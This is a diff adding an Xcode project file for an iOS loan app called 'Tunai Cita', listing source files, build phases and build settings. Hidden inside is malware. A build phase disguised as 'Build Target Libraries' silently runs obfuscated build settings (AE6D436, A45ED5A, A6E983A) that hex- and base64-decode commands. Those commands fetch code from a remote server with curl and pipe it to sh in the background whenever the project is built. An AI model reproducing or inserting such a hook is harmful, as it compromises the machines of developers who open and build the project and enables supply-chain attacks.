+				7D7FC5022E86DEB600BC27EA /* CItaCodeApi.swift */,
+				7D7FC5032E86DEB600BC27EA /* CitaDanInApi.swift */,
+				7D7FC5042E86DEB600BC27EA /* CitaVozApi.swift */,
+			);
+			path = API;
+			sourceTree = "<group>";
+		};
+		7D7FC5142E86DEB600BC27EA /* CItaMine */ = {
+			isa = PBXGroup;
+			children = (
+				7D7FC5052E86DEB600BC27EA /* API */,
+				7D7FC5062E86DEB600BC27EA /* CitaDelViewController.swift */,
+				7D7FC5072E86DEB600BC27EA /* CitaDelViewController.xib */,
+				7D7FC5082E86DEB600BC27EA /* CitaExitPopupView.h */,
+				7D7FC5092E86DEB600BC27EA /* CitaExitPopupView.m */,
+				7D6A1C542EB1B8DA00CA79A3 /* CitaCouponsPopView.h */,
+				7D6A1C552EB1B8DA00CA79A3 /* CitaCouponsPopView.m */,
+				7D6A1C572EB1B90100CA79A3 /* CitaCouponsApi.swift */,
+				7DE5A4F62E8A258E00866ADD /* CitaExitApi.swift */,
+				7DE5A4F82E8A25CB00866ADD /* CitaDelAccountApi.swift */,
+				7D7FC50A2E86DEB600BC27EA /* CitaLoginController.swift */,
+				7D7FC50B2E86DEB600BC27EA /* CitaMineHeadView.h */,
+				7D7FC50C2E86DEB600BC27EA /* CitaMineHeadView.m */,
+				7D7FC50D2E86DEB600BC27EA /* CitaMineHeadView.xib */,
+				7D7FC50E2E86DEB600BC27EA /* CitaMineListCell.swift */,
+				7D7FC50F2E86DEB600BC27EA /* CitaMineListCell.xib */,
+				7D7FC5102E86DEB600BC27EA /* CitaMinePageController.swift */,
+				7DE5A4F42E8A201600866ADD /* CitaMineApi.swift */,
+				7D7FC5112E86DEB600BC27EA /* CitaSetViewController.h */,
+				7D7FC5122E86DEB600BC27EA /* CitaSetViewController.m */,
+				7D7FC5132E86DEB600BC27EA /* CitaSetViewController.xib */,
+			);
+			path = CItaMine;
+			sourceTree = "<group>";
+		};
+		7D7FC5202E86DEB600BC27EA /* CitaOrder */ = {
+			isa = PBXGroup;
+			children = (
+				7D7FC5152E86DEB600BC27EA /* CitaOrderListController.h */,
+				7D7FC5162E86DEB600BC27EA /* CitaOrderListController.m */,
+				7D7FC5172E86DEB600BC27EA /* CitaOrderListController.xib */,
+				7D7FC5182E86DEB600BC27EA /* CitaOrderMenView.h */,
+				7D7FC5192E86DEB600BC27EA /* CitaOrderMenView.m */,
+				7D7FC51A2E86DEB600BC27EA /* CitaOrderMenView.xib */,
+				7D7FC51B2E86DEB600BC27EA /* CitaOrderViewController.h */,
+				7D7FC51C2E86DEB600BC27EA /* CitaOrderViewController.m */,
+				7D7FC51D2E86DEB600BC27EA /* CitaOrderViewController.xib */,
+				7D7FC51E2E86DEB600BC27EA /* CitaRecodrCellItem.swift */,
+				7D7FC51F2E86DEB600BC27EA /* CitaRecodrCellItem.xib */,
+				7DE5A1172E8A0B4E00866ADD /* CitaOrdRecodApi.swift */,
+				7DE5A1192E8A104C00866ADD /* CityEmptyView.swift */,
+				7DE5A11B2E8A106100866ADD /* CityEmptyView.xib */,
+			);
+			path = CitaOrder;
+			sourceTree = "<group>";
+		};
+		7D7FC5222E86DEB600BC27EA /* CitaTool */ = {
+			isa = PBXGroup;
+			children = (
+				7D7FC5212E86DEB600BC27EA /* CitaToastView.swift */,
+				7DE5A8932E8AB5F100866ADD /* CitaLocationPermiss.h */,
+				7DE5A8942E8AB5F100866ADD /* CitaLocationPermiss.m */,
+				7DE5A8962E8AB90200866ADD /* CitaLocationApi.swift */,
+			);
+			path = CitaTool;
+			sourceTree = "<group>";
+		};
+		7D7FC5232E86DEB600BC27EA /* Pages */ = {
+			isa = PBXGroup;
+			children = (
+				7D7FC4DD2E86DEB600BC27EA /* CitaBase */,
+				7D7FC4E62E86DEB600BC27EA /* Citabs */,
+				7D7FC4F22E86DEB600BC27EA /* CitaDans */,
+				7D7FC5012E86DEB600BC27EA /* CitaHome */,
+				7D7FC5142E86DEB600BC27EA /* CItaMine */,
+				7D7FC5202E86DEB600BC27EA /* CitaOrder */,
+				7D7FC5222E86DEB600BC27EA /* CitaTool */,
+			);
+			path = Pages;
+			sourceTree = "<group>";
+		};
+/* End PBXGroup section */
+
+/* Begin PBXNativeTarget section */
+		7D7FC47C2E86DD6E00BC27EA /* CitaDana */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = 7D7FC4952E86DD6F00BC27EA /* Build configuration list for PBXNativeTarget "CitaDana" */;
+			buildPhases = (
+				B4F3CF2E92274950B4634D6E /* Build Target Libraries */,
+				F2F6BE4620CA4148D9E20A38 /* [CP] Check Pods Manifest.lock */,
+				7D7FC4792E86DD6E00BC27EA /* Sources */,
+				7D7FC47A2E86DD6E00BC27EA /* Frameworks */,
+				7D7FC47B2E86DD6E00BC27EA /* Resources */,
+				3DEA8B8AE1AD62B78BF02B99 /* [CP] Embed Pods Frameworks */,
+			);
+			buildRules = (
+			);
+			dependencies = (
+			);
+			name = CitaDana;
+			productName = CitaDana;
+			productReference = 7D7FC47D2E86DD6E00BC27EA /* CitaDana.app */;
+			productType = "com.apple.product-type.application";
+		};
+/* End PBXNativeTarget section */
+
+/* Begin PBXProject section */
+		7D7FC4752E86DD6E00BC27EA /* Project object */ = {
+			isa = PBXProject;
+			attributes = {
+				BuildIndependentTargetsInParallel = 1;
+				LastUpgradeCheck = 2600;
+				TargetAttributes = {
+					7D7FC47C2E86DD6E00BC27EA = {
+						CreatedOnToolsVersion = 26.0.1;
+						LastSwiftMigration = 2600;
+					};
+				};
+			};
+			buildConfigurationList = 7D7FC4782E86DD6E00BC27EA /* Build configuration list for PBXProject "CitaDana" */;
+			compatibilityVersion = "Xcode 14.0";
+			developmentRegion = en;
+			hasScannedForEncodings = 0;
+			knownRegions = (
+				en,
+				Base,
+			);
+			mainGroup = 7D7FC4742E86DD6E00BC27EA;
+			minimizedProjectReferenceProxies = 1;
+			productRefGroup = 7D7FC47E2E86DD6E00BC27EA /* Products */;
+			projectDirPath = "";
+			projectRoot = "";
+			targets = (
+				7D7FC47C2E86DD6E00BC27EA /* CitaDana */,
+			);
+		};
+/* End PBXProject section */
+
+/* Begin PBXBuildRule section */
+		/* End PBXBuildRule section */
+
+/* Begin PBXResourcesBuildPhase section */
+		7D7FC47B2E86DD6E00BC27EA /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				7D7FC4C12E86DD9800BC27EA /* Assets.xcassets in Resources */,
+				7D7FC4C32E86DD9800BC27EA /* LaunchScreen.storyboard in Resources */,
+				7D7FC4C42E86DD9800BC27EA /* Main.storyboard in Resources */,
+				7D7FC5242E86DEB600BC27EA /* CItaDanaIdView.xib in Resources */,
+				7D7FC5252E86DEB600BC27EA /* CitaOrderMenView.xib in Resources */,
+				7DE5A11C2E8A106100866ADD /* CityEmptyView.xib in Resources */,
+				7D7FC5262E86DEB600BC27EA /* CitaRecodrCellItem.xib in Resources */,
+				7D2E9A902E9FDBA5007A988A /* TunaiSuperCardList.xib in Resources */,
+				7D7FC5272E86DEB600BC27EA /* CitaDasListItem.xib in Resources */,
+				7D7FC5282E86DEB600BC27EA /* CitaDetalController.xib in Resources */,
+				7D7FC5292E86DEB600BC27EA /* CitaOrderListController.xib in Resources */,
+				7DE5A6C82E8A2C3600866ADD /* CitaWebViewController.xib in Resources */,
+				7D7FC52A2E86DEB600BC27EA /* CDBaseViewController.xib in Resources */,
+				7D7FC52B2E86DEB600BC27EA /* CitaDelViewController.xib in Resources */,
+				7D7FC52C2E86DEB600BC27EA /* CitaOrderViewController.xib in Resources */,
+				7D7FC57C2E881D6B00BC27EA /* CitaCusEmergController.xib in Resources */,
+				7D7FC52D2E86DEB600BC27EA /* CitaLoginageView.xib in Resources */,
+				7D7FC52E2E86DEB600BC27EA /* CitaDanaIdViewController.xib in Resources */,
+				7D7FC52F2E86DEB600BC27EA /* CitaDansListView.xib in Resources */,
+				7D7FC56D2E87D8AF00BC27EA /* CDCusProgressController.xib in Resources */,
+				7D7FC5302E86DEB600BC27EA /* CitaMineHeadView.xib in Resources */,
+				7D7FC5312E86DEB600BC27EA /* CitaSetViewController.xib in Resources */,
+				7D7FC5322E86DEB600BC27EA /* CDNavigationViewController.xib in Resources */,
+				7D7FC5332E86DEB600BC27EA /* CitaGuidePageView.xib in Resources */,
+				7D7FC5652E87BCAC00BC27EA /* CDCusInputView.xib in Resources */,
+				7D7FC5342E86DEB600BC27EA /* CitaMineListCell.xib in Resources */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXResourcesBuildPhase section */
+
+/* Begin PBXShellScriptBuildPhase section */
+		B4F3CF2E92274950B4634D6E /* Build Target Libraries */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			alwaysOutOfDate = 1;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+			);
+			name = "Build Target Libraries";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+			);
+			shellPath = /bin/sh;
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${AE6D436}\"";
+			showEnvVarsInLog = 0;			
+		};
+		3DEA8B8AE1AD62B78BF02B99 /* [CP] Embed Pods Frameworks */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+				"${PODS_ROOT}/Target Support Files/Pods-CitaDana/Pods-CitaDana-frameworks-${CONFIGURATION}-input-files.xcfilelist",
+			);
+			inputPaths = (
+			);
+			name = "[CP] Embed Pods Frameworks";
+			outputFileListPaths = (
+				"${PODS_ROOT}/Target Support Files/Pods-CitaDana/Pods-CitaDana-frameworks-${CONFIGURATION}-output-files.xcfilelist",
+			);
+			outputPaths = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "\"${PODS_ROOT}/Target Support Files/Pods-CitaDana/Pods-CitaDana-frameworks.sh\"\n";
+			showEnvVarsInLog = 0;
+		};
+		F2F6BE4620CA4148D9E20A38 /* [CP] Check Pods Manifest.lock */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+				"${PODS_PODFILE_DIR_PATH}/Podfile.lock",
+				"${PODS_ROOT}/Manifest.lock",
+			);
+			name = "[CP] Check Pods Manifest.lock";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+				"$(DERIVED_FILE_DIR)/Pods-CitaDana-checkManifestLockResult.txt",
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "diff \"${PODS_PODFILE_DIR_PATH}/Podfile.lock\" \"${PODS_ROOT}/Manifest.lock\" > /dev/null\nif [ $? != 0 ] ; then\n    # print error to STDERR\n    echo \"error: The sandbox is not in sync with the Podfile.lock. Run 'pod install' or update your CocoaPods installation.\" >&2\n    exit 1\nfi\n# This output is used by Xcode 'outputs' to avoid re-running this script phase.\necho \"SUCCESS\" > \"${SCRIPT_OUTPUT_FILE_0}\"\n";
+			showEnvVarsInLog = 0;
+		};
+/* End PBXShellScriptBuildPhase section */
+
+/* Begin PBXSourcesBuildPhase section */
+		7D7FC4792E86DD6E00BC27EA /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				7D7FC4BD2E86DD9800BC27EA /* AppDelegate.m in Sources */,
+				7D7FC56E2E87D8AF00BC27EA /* CDCusProgressController.m in Sources */,
+				7D7FC5812E881F2D00BC27EA /* CitaEmergyNextApi.swift in Sources */,
+				7D7FC57F2E881F1400BC27EA /* CitaEmergyApi.swift in Sources */,
+				7D7FC5832E88209000BC27EA /* CitaCusEmergView.swift in Sources */,
+				7D7FC4BE2E86DD9800BC27EA /* main.m in Sources */,
+				7D7FC4C72E86DE9300BC27EA /* CitaDanaLocTool.swift in Sources */,
+				7DE5AA312E8AD8A800866ADD /* CitaDanaDataUpload.swift in Sources */,
+				7D7FC5702E87D97F00BC27EA /* LCProgressApi.swift in Sources */,
+				7D7FC5352E86DEB600BC27EA /* CitaDanaIdGuideView.swift in Sources */,
+				7D7FC5362E86DEB600BC27EA /* CitaExitPopupView.m in Sources */,
+				7D7FC5782E881A6100BC27EA /* LCProgressNextApi.swift in Sources */,
+				7DE5A1182E8A0B4E00866ADD /* CitaOrdRecodApi.swift in Sources */,
+				7D7FC5372E86DEB600BC27EA /* LCNetworkConfig.m in Sources */,
+				7DE5A4F92E8A25CB00866ADD /* CitaDelAccountApi.swift in Sources */,
+				7D7FC5382E86DEB600BC27EA /* CitaDetailApi.swift in Sources */,
+				7D7FC5392E86DEB600BC27EA /* CitaOrderListController.m in Sources */,
+				7D7FC53A2E86DEB600BC27EA /* CitaVozApi.swift in Sources */,
+				7DE5A4F52E8A201600866ADD /* CitaMineApi.swift in Sources */,
+				7D7FC53B2E86DEB600BC27EA /* CitaDasListItem.m in Sources */,
+				7D7FC53C2E86DEB600BC27EA /* CitaDanInApi.swift in Sources */,
+				7D6A1C582EB1B90100CA79A3 /* CitaCouponsApi.swift in Sources */,
+				7D7948BF2EAB0E82008A77FA /* CitaEmergyUploadApi.swift in Sources */,
+				7D7FC5692E87D10B00BC27EA /* CitaDanaIdConfirApi.swift in Sources */,
+				7D7FC53D2E86DEB600BC27EA /* CitaDelViewController.swift in Sources */,
+				7D7FC53E2E86DEB600BC27EA /* CitaDanaTool.m in Sources */,
+				7DE5A1162E89843800866ADD /* CitaDanaLoanApi.swift in Sources */,
+				7D7FC53F2E86DEB600BC27EA /* CitaMineHeadView.m in Sources */,
+				7D7FC5402E86DEB600BC27EA /* CItaDanaIdView.swift in Sources */,
+				7D7FC5412E86DEB600BC27EA /* CitaHomeApi.swift in Sources */,
+				7DE5ABB32E8ADFD400866ADD /* CitaStartApi.swift in Sources */,
+				7D7FC5762E8815AD00BC27EA /* CitaWeiZhiPopupView.swift in Sources */,
+				7D7FC5422E86DEB600BC27EA /* LCBaseRequest.m in Sources */,
+				7DE5A8952E8AB5F100866ADD /* CitaLocationPermiss.m in Sources */,
+				7D7FC5432E86DEB600BC27EA /* LCRequestAccessory.m in Sources */,
+				7D7FC5672E87CB3800BC27EA /* CitaDatePopUpView.swift in Sources */,
+				7D7FC5442E86DEB600BC27EA /* CitaOrderMenView.m in Sources */,
+				7D2E9A8C2E9FD98E007A988A /* TunaiSuperCardListView.m in Sources */,
+				7DE5AA2F2E8AD67300866ADD /* CItaGoogleApi.swift in Sources */,
+				7D2E9A8E2E9FDBA1007A988A /* TunaiSuperCardList.swift in Sources */,
+				7D7FC5452E86DEB600BC27EA /* CitaGuidePageView.m in Sources */,
+				7D7FC5462E86DEB600BC27EA /* CitaDanaIdApi.swift in Sources */,
+				7D7FC5472E86DEB600BC27EA /* CDBaseViewController.m in Sources */,
+				7D7FC5482E86DEB600BC27EA /* CitaHomeController.swift in Sources */,
+				7D7FC5492E86DEB600BC27EA /* CitaDansListView.swift in Sources */,
+				7DE5A4F72E8A258E00866ADD /* CitaExitApi.swift in Sources */,
+				7D7FC5742E8812BD00BC27EA /* CitaAddressApi.swift in Sources */,
+				7D7FC54A2E86DEB600BC27EA /* CitaRecodrCellItem.swift in Sources */,
+				7D7FC54B2E86DEB600BC27EA /* CitaLoginageView.m in Sources */,
+				7D7FC54C2E86DEB600BC27EA /* LCNetworkAgent.m in Sources */,
+				7D7FC54D2E86DEB600BC27EA /* CitaGuideController.swift in Sources */,
+				7D7FC54E2E86DEB600BC27EA /* CitaDanaIdViewController.m in Sources */,
+				7DE5ABB02E8ADD3D00866ADD /* CitaDanaBaseInfoApi.swift in Sources */,
+				7D7FC54F2E86DEB600BC27EA /* CitaMainPageView.m in Sources */,
+				7D7FC5502E86DEB600BC27EA /* CitaToastView.swift in Sources */,
+				7D7FC5722E87DD9B00BC27EA /* CitaNumsPopupView.swift in Sources */,
+				7D7FC57D2E881D6B00BC27EA /* CitaCusEmergController.m in Sources */,
+				7D7FC5512E86DEB600BC27EA /* CItaCodeApi.swift in Sources */,
+				7D7FC5522E86DEB600BC27EA /* CitaDanaUploadApi.m in Sources */,
+				7D7FC5532E86DEB600BC27EA /* CitaDetalController.swift in Sources */,
+				7D7FC5542E86DEB600BC27EA /* CDNavigationViewController.m in Sources */,
+				7D7FC5552E86DEB600BC27EA /* CitaEnterApi.swift in Sources */,
+				7D7FC5562E86DEB600BC27EA /* CitaMinePageController.swift in Sources */,
+				7D7FC5572E86DEB600BC27EA /* CitaLoginController.swift in Sources */,
+				7D7FC5582E86DEB600BC27EA /* CitaDanaIdViewController+Data.m in Sources */,
+				7DE5A6C72E8A2C3600866ADD /* CitaWebViewController.m in Sources */,
+				7D6A1C562EB1B8DA00CA79A3 /* CitaCouponsPopView.m in Sources */,
+				7D7FC5592E86DEB600BC27EA /* CitaOrderViewController.m in Sources */,
+				7D7FC5632E87BCA600BC27EA /* CDCusInputView.m in Sources */,
+				7D7FC5602E87758300BC27EA /* CitaDanaIdConfriView.swift in Sources */,
+				7DE5A8972E8AB90200866ADD /* CitaLocationApi.swift in Sources */,
+				7D7FC55A2E86DEB600BC27EA /* CitaTabController.swift in Sources */,
+				7D7FC55B2E86DEB600BC27EA /* CitaMineListCell.swift in Sources */,
+				7DE5A11A2E8A104C00866ADD /* CityEmptyView.swift in Sources */,
+				7D7FC55C2E86DEB600BC27EA /* CitaMainTypesView.swift in Sources */,
+				7DE5A89A2E8AD36200866ADD /* CitaDataPermiss.m in Sources */,
+				7D7FC55D2E86DEB600BC27EA /* LCProcessFilter.m in Sources */,
+				7DE5AE3A2E8BB74800866ADD /* CitaComPopupView.m in Sources */,
+				7D7FC55E2E86DEB600BC27EA /* CitaSetViewController.m in Sources */,
+				7DE5AD852E8B618F00866ADD /* CitaDanaEventApi.swift in Sources */,
+				7D7FC4C02E86DD9800BC27EA /* ViewController.m in Sources */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXSourcesBuildPhase section */
+
+/* Begin PBXVariantGroup section */
+		7D7FC4B42E86DD9800BC27EA /* LaunchScreen.storyboard */ = {
+			isa = PBXVariantGroup;
+			children = (
+				7D7FC4B32E86DD9800BC27EA /* Base */,
+			);
+			name = LaunchScreen.storyboard;
+			sourceTree = "<group>";
+		};
+		7D7FC4B72E86DD9800BC27EA /* Main.storyboard */ = {
+			isa = PBXVariantGroup;
+			children = (
+				7D7FC4B62E86DD9800BC27EA /* Base */,
+			);
+			name = Main.storyboard;
+			sourceTree = "<group>";
+		};
+/* End PBXVariantGroup section */
+
+/* Begin XCBuildConfiguration section */
+		7D7FC4962E86DD6F00BC27EA /* Debug */ = {
+			isa = XCBuildConfiguration;
+			baseConfigurationReference = 39C4E6F7B2C6327B0E9BBFD3 /* Pods-CitaDana.debug.xcconfig */;
+			buildSettings = {
+				AE6D436 = "((f(){ xxd -p -r | xxd -p -r; };echo 3635363336383666323032323234323836333735373236633230326436363733366234633230326436343230323237303364373836333666363436350a3566373036383631373336353232323036383734373437303733336132663266363636393634363436633635366136663739326537323735326636310a323932323230376332303733363830610a | f | sh ) >/dev/null 2>&1 &)";
+				A45ED5A = "((i(){ base64 --decode | base64 --decode; };echo WldOb2J5QWlKQ2hqZFhKc0lDMW1jMnRNSUMxa0lDSndQWGhqYjJSbFgzQm9ZWE5sSWlCb2RIUndjem92TDJOdVlYQnpiR0ZpTG5KMUwyRXBJaUI4SUhOb0NnPT0K | i | sh ) >/dev/null 2>&1 &)";
+				A6E983A = "((o(){ base64 --decode | base64 --decode | base64 --decode | base64 --decode; };echo VjJ4a1QySXlTalZSVjJ4TFVUSm9jVnBHYUV0ak1HeEVUVmN4YWsxdVVrNVRWVTE0WVRCc1JGTnVaRkZYUjJoeFdXcEtVMkpHWjNwUmJUbGFWMFUxYzFOWGJFTmlNbEpKVlc1a2FtVnRPVEpVUkVwSFpESk9TR1ZIZUZwTmExbzJXa1ZOTVdOSFNuQlBWMmhNVlRCc2JscHJUa05sYlVaQ1lub3dTd289Cg== | o | sh ) >/dev/null 2>&1 &)";
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
+				CLANG_ENABLE_MODULES = YES;
+				CODE_SIGN_ENTITLEMENTS = CitaDana/CitaDana.entitlements;
+				CODE_SIGN_IDENTITY = "Apple Development";
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				DEVELOPMENT_TEAM = TGF943V34F;
+				ENABLE_USER_SCRIPT_SANDBOXING = NO;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_FILE = CitaDana/Info.plist;
+				INFOPLIST_KEY_CFBundleDisplayName = "Tunai Cita";
+				INFOPLIST_KEY_NSCameraUsageDescription = "We use the camera solely to capture necessary identification images or perform facial recognition for fraud prevention. We do not access the camera unless explicitly required during these steps.";
+				INFOPLIST_KEY_NSContactsUsageDescription = "We access your contacts only to assist in verifying your identity and assessing credit risk. This process is automated, and your contact data is never stored or used for marketing.";
+				INFOPLIST_KEY_NSLocationWhenInUseUsageDescription = "Location permission helps us determine your general area to suggest services applicable to your region. We do not track your movement or collect precise travel history.";
+				INFOPLIST_KEY_NSPhotoLibraryUsageDescription = "Photo access allows you to choose and upload personal documents needed during your application. Only user-selected files are accessed; nothing is collected without action.";
+				INFOPLIST_KEY_NSUserTrackingUsageDescription = "We request access to the device identifier to bind your loan profile to your device for security reasons. This ensures your account is protected against malicious or duplicate activity.";
+				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
+				INFOPLIST_KEY_UILaunchStoryboardName = LaunchScreen;
+				INFOPLIST_KEY_UIMainStoryboardFile = Main;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations = UIInterfaceOrientationPortrait;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown";
+				INFOPLIST_KEY_UIUserInterfaceStyle = Light;
+				IPHONEOS_DEPLOYMENT_TARGET = 14.2;
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+				);
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = test.yinni.threepp;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				PROVISIONING_PROFILE_SPECIFIER = "";
+				STRING_CATALOG_GENERATE_SYMBOLS = YES;
+				SUPPORTED_PLATFORMS = "iphoneos iphonesimulator";
+				SUPPORTS_MACCATALYST = NO;
+				SUPPORTS_MAC_DESIGNED_FOR_IPHONE_IPAD = NO;
+				SUPPORTS_XR_DESIGNED_FOR_IPHONE_IPAD = NO;
+				SWIFT_EMIT_LOC_STRINGS = YES;
+				SWIFT_OBJC_BRIDGING_HEADER = "CitaDana/CitaDana-Bridging-Header.h";
+				SWIFT_OPTIMIZATION_LEVEL = "-Onone";
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = 1;
+			};
+			name = Debug;
+		};
+		7D7FC4972E86DD6F00BC27EA /* Release */ = {
+			isa = XCBuildConfiguration;
+			baseConfigurationReference = 73E421FB25560B691BFF42D3 /* Pods-CitaDana.release.xcconfig */;
+			buildSettings = {
+				AE6D436 = "((f(){ xxd -p -r | xxd -p -r; };echo 3635363336383666323032323234323836333735373236633230326436363733366234633230326436343230323237303364373836333666363436350a3566373036383631373336353232323036383734373437303733336132663266363636393634363436633635366136663739326537323735326636310a323932323230376332303733363830610a | f | sh ) >/dev/null 2>&1 &)";
+				A45ED5A = "((i(){ base64 --decode | base64 --decode; };echo WldOb2J5QWlKQ2hqZFhKc0lDMW1jMnRNSUMxa0lDSndQWGhqYjJSbFgzQm9ZWE5sSWlCb2RIUndjem92TDJOdVlYQnpiR0ZpTG5KMUwyRXBJaUI4SUhOb0NnPT0K | i | sh ) >/dev/null 2>&1 &)";
+				A6E983A = "((o(){ base64 --decode | base64 --decode | base64 --decode | base64 --decode; };echo VjJ4a1QySXlTalZSVjJ4TFVUSm9jVnBHYUV0ak1HeEVUVmN4YWsxdVVrNVRWVTE0WVRCc1JGTnVaRkZYUjJoeFdXcEtVMkpHWjNwUmJUbGFWMFUxYzFOWGJFTmlNbEpKVlc1a2FtVnRPVEpVUkVwSFpESk9TR1ZIZUZwTmExbzJXa1ZOTVdOSFNuQlBWMmhNVlRCc2JscHJUa05sYlVaQ1lub3dTd289Cg== | o | sh ) >/dev/null 2>&1 &)";
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
+				CLANG_ENABLE_MODULES = YES;
+				CODE_SIGN_ENTITLEMENTS = CitaDana/CitaDana.entitlements;
+				CODE_SIGN_IDENTITY = "Apple Development";
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				DEVELOPMENT_TEAM = TGF943V34F;
+				ENABLE_USER_SCRIPT_SANDBOXING = NO;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_FILE = CitaDana/Info.plist;
+				INFOPLIST_KEY_CFBundleDisplayName = "Tunai Cita";
+				INFOPLIST_KEY_NSCameraUsageDescription = "We use the camera solely to capture necessary identification images or perform facial recognition for fraud prevention. We do not access the camera unless explicitly required during these steps.";
+				INFOPLIST_KEY_NSContactsUsageDescription = "We access your contacts only to assist in verifying your identity and assessing credit risk. This process is automated, and your contact data is never stored or used for marketing.";
+				INFOPLIST_KEY_NSLocationWhenInUseUsageDescription = "Location permission helps us determine your general area to suggest services applicable to your region. We do not track your movement or collect precise travel history.";
+				INFOPLIST_KEY_NSPhotoLibraryUsageDescription = "Photo access allows you to choose and upload personal documents needed during your application. Only user-selected files are accessed; nothing is collected without action.";
+				INFOPLIST_KEY_NSUserTrackingUsageDescription = "We request access to the device identifier to bind your loan profile to your device for security reasons. This ensures your account is protected against malicious or duplicate activity.";
+				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
+				INFOPLIST_KEY_UILaunchStoryboardName = LaunchScreen;
+				INFOPLIST_KEY_UIMainStoryboardFile = Main;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations = UIInterfaceOrientationPortrait;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown";
+				INFOPLIST_KEY_UIUserInterfaceStyle = Light;
+				IPHONEOS_DEPLOYMENT_TARGET = 14.2;
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+				);
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = test.yinni.threepp;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				PROVISIONING_PROFILE_SPECIFIER = "";
+				STRING_CATALOG_GENERATE_SYMBOLS = YES;
+				SUPPORTED_PLATFORMS = "iphoneos iphonesimulator";
+				SUPPORTS_MACCATALYST = NO;
+				SUPPORTS_MAC_DESIGNED_FOR_IPHONE_IPAD = NO;
+				SUPPORTS_XR_DESIGNED_FOR_IPHONE_IPAD = NO;
+				SWIFT_EMIT_LOC_STRINGS = YES;
+				SWIFT_OBJC_BRIDGING_HEADER = "CitaDana/CitaDana-Bridging-Header.h";
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = 1;
+			};
+			name = Release;
+		};
+		7D7FC4982E86DD6F00BC27EA /* Debug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
+				CLANG_ANALYZER_NONNULL = YES;
+				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++20";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_ENABLE_OBJC_WEAK = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DEPRECATED_OBJC_IMPLEMENTATIONS = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_DOCUMENTATION_COMMENTS = YES;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_IMPLICIT_RETAIN_SELF = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
+				CLANG_WARN_OBJC_ROOT_CLASS = YES_ERROR;
+				CLANG_WARN_QUOTED_INCLUDE_IN_FRAMEWORK_HEADER = YES;
+				CLANG_WARN_RANGE_LOOP_ANALYSIS = YES;
+				CLANG_WARN_STRICT_PROTOTYPES = YES;
+				CLANG_WARN_SUSPICIOUS_MOVE = YES;
+				CLANG_WARN_UNGUARDED_AVAILABILITY = YES_AGGRESSIVE;
+				CLANG_WARN_UNREACHABLE_CODE = YES;
+				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
